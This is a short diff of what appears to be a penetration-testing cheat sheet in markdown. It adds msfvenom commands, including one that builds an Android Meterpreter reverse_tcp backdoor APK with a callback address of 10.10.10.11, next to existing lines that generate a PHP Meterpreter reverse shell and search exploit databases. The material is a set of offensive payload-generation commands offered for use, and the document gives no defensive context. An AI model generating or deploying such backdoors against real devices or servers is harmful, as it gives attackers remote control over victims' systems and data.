@@ -186,6 +186,11 @@
 
 `msfvenom -p php/meterpreter/reverse_tcp lhost=<ip_host> lport=4444 -f raw`
 
+`msfvenom -l`
+
+`msfvenom -p android/meterpreter/reverse_tcp --platform android -a dalvik LHOST=10.10.10.11 R > Desktop/Backdoor.apk`
+
+
 `searchsploit linux kernel 4.8.0`
 
 `searchsploit -m <code>`
